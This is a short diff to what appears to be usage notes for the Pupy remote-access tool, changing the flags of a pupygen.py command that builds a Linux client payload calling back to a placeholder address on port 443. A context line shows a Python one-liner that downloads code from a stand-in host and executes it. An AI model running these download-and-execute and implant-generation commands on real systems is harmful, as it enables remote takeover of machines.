@@ -131,7 +131,7 @@ python -c 'import urllib;exec urllib.urlopen("http://X.X.X.X:8080/index").read()
 ```
 For linux another option is to generate an ELF with
 ```
-./pupygen.py -f client -O linux -A x64 (or ./pupygen.py -f client -O linux -A x64 connect --host 192.168.xxx.xxx:443 -t ssl)
+./pupygen.py -f client -O linux -A x64 -o linux (or ./pupygen.py -f client -O linux -A x64 -o linux connect --host 192.168.xxx.xxx:443 -t ssl)
 ```
 but now it's failed, it will warning "[-] payload generation failed: Template not found (...\pupyx64.lin)"
 
